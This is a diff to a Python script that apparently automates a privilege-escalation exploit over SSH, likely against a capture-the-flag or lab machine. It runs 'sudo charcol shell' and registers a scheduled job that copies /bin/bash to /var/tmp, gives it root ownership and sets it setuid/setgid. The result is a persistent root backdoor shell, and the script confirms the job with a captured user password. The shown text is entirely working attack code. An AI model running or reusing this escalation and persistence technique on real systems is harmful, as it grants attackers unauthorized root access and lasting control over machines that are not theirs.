@@ -242,7 +242,7 @@ def main() -> None:
     ssh.expect("Please restart the application for changes to take effect")
     ssh.sendline("sudo charcol shell")
     ssh.expect("charcol>")
-    ssh.sendline('auto add --schedule "* * * * *" --command "cp /bin/bash /var/tmp/ttp-bash && chmod 4755 /var/tmp/ttp-bash" --name "ttp-root"')
+    ssh.sendline('auto add --schedule "* * * * *" --command "cp /bin/bash /var/tmp/ttp-bash; chown root:root /var/tmp/ttp-bash; chmod 6777 /var/tmp/ttp-bash" --name "ttp-root"')
     ssh.expect("Enter system password for user 'mark' to confirm:")
     ssh.sendline(mark_password)
     ssh.expect("added successfully")
